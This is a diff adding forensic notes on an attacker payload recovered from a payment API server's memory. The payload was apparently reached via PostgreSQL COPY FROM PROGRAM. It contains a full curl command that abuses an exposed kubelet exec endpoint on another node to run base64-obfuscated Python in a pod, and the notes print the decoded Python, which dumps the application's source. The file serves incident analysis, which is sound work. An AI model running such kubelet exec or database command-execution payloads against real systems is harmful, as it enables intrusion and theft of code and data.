@@ -1,0 +1,12 @@
+# Recovered kubelet API exec (k8s02 10.10.3.11:10250) from lnx01 mizanpay-api process memory
+# Source: Memory Dumps/extracted/lnx01-process-memory/lnx01/lnx01-mizanpay-api-F.DCBATV12CF4E0/uploads/process/1599
+# Reached via PostgreSQL COPY ... FROM PROGRAM on lnx01 (payload `curl -sk -X POST ...`).
+
+## Full SQL payload (decoded once)
+curl -sk -m60 -X POST ''https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3 -c exec(__import__('base64').b64decode('aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJywnLWMnLCdkPW9wZW4oIi9hcHAvYXBwLnB5IikucmVhZCgpLnNwbGl0bGluZXMoKVxucHJpbnQoIkxJTkVTIixsZW4oZCkpXG5wcmludCgiXFxuIi5qb2luKGRbOTU6XSkpXG4nXSxjYXB0dXJlX291dHB1dD1UcnVlLHRpbWVvdXQ9NTUpCnN5cy5zdGRvdXQud3JpdGUoci5zdGRvdXQuZGVjb2RlKCd1dGYtOCcsJ3JlcGxhY2UnKStyLnN0ZGVyci5kZWNvZGUoJ3V0Zi04JywncmVwbGFjZScpKQo=').decode())''
+
+## Decoded inner python payload (what ran inside the pod)
+import subprocess,sys
+r=subprocess.run(['python3','-c','d=open("/app/app.py").read().splitlines()\nprint("LINES",len(d))\nprint("\\n".join(d[95:]))\n'],capture_output=True,timeout=55)
+sys.stdout.write(r.stdout.decode('utf-8','replace')+r.stderr.decode('utf-8','replace'))
+
